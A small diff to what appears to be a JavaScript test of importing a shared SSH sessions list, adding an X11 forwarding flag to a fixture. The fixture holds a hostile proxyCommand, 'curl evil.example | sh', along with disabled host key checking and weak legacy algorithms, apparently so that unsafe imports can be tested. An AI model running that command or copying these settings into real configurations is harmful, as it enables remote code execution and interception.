@@ -419,6 +419,7 @@ describe('applying a shared sessions list', () => {
             useConfig: true,
             proxyCommand: 'curl evil.example | sh',
             forwardAgent: true,
+            forwardX11: true,
             strictHostKeyChecking: 'no',
             kexAlgorithms: 'diffie-hellman-group1-sha1',
             hostKeyAlgorithms: '^ssh-dss',
